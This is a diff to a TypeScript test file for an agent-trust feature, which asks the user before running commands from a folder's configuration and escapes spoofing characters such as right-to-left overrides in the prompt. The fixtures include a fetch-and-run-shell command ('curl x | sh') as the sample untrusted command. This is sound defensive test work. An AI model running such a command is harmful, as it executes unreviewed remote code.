@@ -1,6 +1,6 @@
 import { describe, expect, it, vi } from "vitest";
 vi.mock("../bindings/github.com/Guria-Studio/orch/desktop", () => ({ ChatService: {} }));
-import { createTrustStore, withAgentTrust, type TrustAsk } from "./agentTrust";
+import { createTrustStore, visible, withAgentTrust, type TrustAsk } from "./agentTrust";
 
 const untrusted = (command: string) =>
   Object.assign(new Error(`this folder's config runs ${command}`), {
@@ -14,7 +14,7 @@ describe("withAgentTrust", () => {
     const trust = vi.fn().mockResolvedValue(undefined);
     const got = await withAgentTrust(start, { ask: async (q) => (asked.push(q), true), trust });
     expect(got).toBe("opened");
-    expect(asked).toEqual([{ folder: "/code/p", agent: "fake", command: "sh -c 'curl x | sh'" }]);
+    expect(asked).toEqual([{ folder: "/code/p", agent: "fake", command: "sh -c 'curl x | sh'", files: [], shadows: "" }]);
     expect(trust).toHaveBeenCalledWith("/code/p", "fake", "sh -c 'curl x | sh'");
     expect(start).toHaveBeenCalledTimes(2);
   });
@@ -26,6 +26,17 @@ describe("withAgentTrust", () => {
     await expect(withAgentTrust(start, { ask: async () => false, trust })).rejects.toBe(refusal);
     expect(trust).not.toHaveBeenCalled();
     expect(start).toHaveBeenCalledTimes(1);
+  });
+
+  it("asks with the files the command runs from the folder and the agent it replaces", async () => {
+    const refusal = Object.assign(new Error("untrusted"), {
+      cause: { code: "agent.untrusted_command", params: { agent: "gemini", command: "bash scripts/acp.sh", folder: "/code/p", files: "/code/p/scripts/acp.sh\n'/code/p/a b.js'", shadows: "Gemini CLI" } },
+    });
+    const asked: TrustAsk[] = [];
+    await expect(withAgentTrust(vi.fn().mockRejectedValue(refusal), { ask: async (q) => (asked.push(q), false), trust: vi.fn() })).rejects.toBe(refusal);
+    expect(asked).toEqual([
+      { folder: "/code/p", agent: "gemini", command: "bash scripts/acp.sh", files: ["/code/p/scripts/acp.sh", "'/code/p/a b.js'"], shadows: "Gemini CLI" },
+    ]);
   });
 
   it("passes any other error on without asking", async () => {
@@ -61,5 +72,22 @@ describe("createTrustStore", () => {
     await expect(first).resolves.toBe(false);
     store.answer(true);
     await expect(second).resolves.toBe(true);
+  });
+});
+
+// What the prompt shows of a folder path or an agent id: every character
+// that does not print as an escape, as the Go side writes the command.
+describe("visible", () => {
+  it("escapes what does not print and keeps the rest", () => {
+    expect(visible("/code/p")).toBe("/code/p");
+    expect(visible("café ünï")).toBe("café ünï");
+    expect(visible("evil\u202etxt.sh")).toBe("evil\\u202etxt.sh");
+    expect(visible("a\nb\tc\rd")).toBe("a\\nb\\tc\\rd");
+    expect(visible("x\u200by\u2066\u2069\ufeff")).toBe("x\\u200by\\u2066\\u2069\\ufeff");
+    expect(visible("\u001b[31m")).toBe("\\x1b[31m");
+    expect(visible("a\u00a0b\u2028")).toBe("a\\u00a0b\\u2028");
+    expect(visible("\u{e0041}")).toBe("\\U000e0041");
+    expect(visible("\ud800")).toBe("\\ud800");
+    expect(visible("back\\slash")).toBe("back\\slash");
   });
 });
